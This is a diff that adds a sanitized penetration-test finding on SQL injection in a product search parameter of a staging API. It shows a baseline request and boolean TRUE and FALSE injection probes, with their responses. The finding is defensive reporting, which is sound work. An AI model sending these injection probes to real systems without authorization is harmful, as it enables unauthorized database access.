@@ -1,0 +1,32 @@
+### F-002 - SQL Injection in Product Search Parameter (SANITIZED)
+### Boolean-based validation (non-destructive)
+
+### Baseline
+GET /api/products?search=chair HTTP/1.1
+Host: staging-api.shop.example
+Accept: application/json
+
+HTTP/1.1 200 OK
+Content-Type: application/json
+
+{"query":"chair","count":2,"items":[{"id":101,"name":"Office Chair"},{"id":118,"name":"Conference Chair"}]}
+
+### Boolean TRUE probe
+GET /api/products?search=chair%27%20OR%20%271%27%3D%271 HTTP/1.1
+Host: staging-api.shop.example
+Accept: application/json
+
+HTTP/1.1 200 OK
+Content-Type: application/json
+
+{"query":"chair' OR '1'='1","count":128,"items":[{"id":101,"name":"Office Chair"},{"id":102,"name":"Desk Lamp"},{"id":103,"name":"Monitor Stand"},"...TRUNCATED..."]}
+
+### Boolean FALSE probe
+GET /api/products?search=chair%27%20AND%20%271%27%3D%272 HTTP/1.1
+Host: staging-api.shop.example
+Accept: application/json
+
+HTTP/1.1 200 OK
+Content-Type: application/json
+
+{"query":"chair' AND '1'='2","count":0,"items":[]}
